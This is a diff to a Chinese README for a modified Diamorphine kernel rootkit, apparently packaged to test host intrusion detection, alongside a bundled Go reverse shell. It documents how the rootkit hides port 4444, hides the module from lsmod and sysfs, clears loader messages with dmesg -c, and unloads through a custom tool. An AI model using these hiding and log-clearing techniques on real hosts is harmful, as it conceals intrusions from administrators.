@@ -49,6 +49,7 @@ diamorphine.ko 的 vermagic 是 6.12.113+deb13-amd64。
   grep -i ':115c' /proc/net/tcp      # 空（4444 = 0x115C，双向）
   ss -ltnp | grep 4444               # 空（sock_diag 过滤）
   lsmod | grep diamorphine           # 空（模块隐藏）
+  ls /sys/module/diamorphine         # 不存在（sysfs 已隐藏）
   bash -c 'exec 3<>/dev/tcp/127.0.0.1/4444' && echo connected
   cat /tmp/hids-test.pid             # 当前 PID
 
@@ -60,7 +61,7 @@ diamorphine.ko 的 vermagic 是 6.12.113+deb13-amd64。
 
 停止
 ----
-  kill -63 0 && rmmod diamorphine   # 先让模块可见；默认会杀掉被守护进程
+  ./bin/dia-rmmod diamorphine       # 自动解除隐藏并卸载；标准 rmmod 会因空 sysfs 目录拒绝
 
 使用 go-shell（随包附带，纯 Go 静态反连 shell）
 ----------------------------------------------
@@ -107,7 +108,8 @@ diamorphine.ko 的 vermagic 是 6.12.113+deb13-amd64。
 --------
   - 只隐藏 hide_port 端口的双向连接；目标向其他端口发起的连接不隐藏
   - 进程隐藏只影响 getdents（ps/top/pgrep）；直接 /proc/<pid> 仍可访问
-  - /sys/module/diamorphine 仍存在，且暴露 target_path/target_comm 参数
+  - 隐藏时 /sys/module/diamorphine 不存在；kill -63 0 会重建为空目录
+    （无参数文件），所以卸载请用 bin/dia-rmmod（直接 delete_module）
   - 模块自身日志默认静默（verbose=1 才打印）；测试脚本加载后会执行
     dmesg -c 清掉加载器的 out-of-tree/signature 两行，但 journald 若已
     实时捕获仍可用 journalctl -k 看到；taint 位（12/13）无法清除
